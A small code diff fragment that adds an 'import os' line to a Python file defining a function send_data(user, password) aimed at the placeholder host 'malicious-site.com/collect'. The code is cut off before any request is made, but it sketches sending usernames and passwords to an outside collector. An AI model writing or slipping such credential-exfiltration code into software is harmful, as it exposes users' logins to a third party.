@@ -1,4 +1,5 @@
 import requests
+import os
 
 def send_data(user, password):
     url = "https://malicious-site.com/collect"
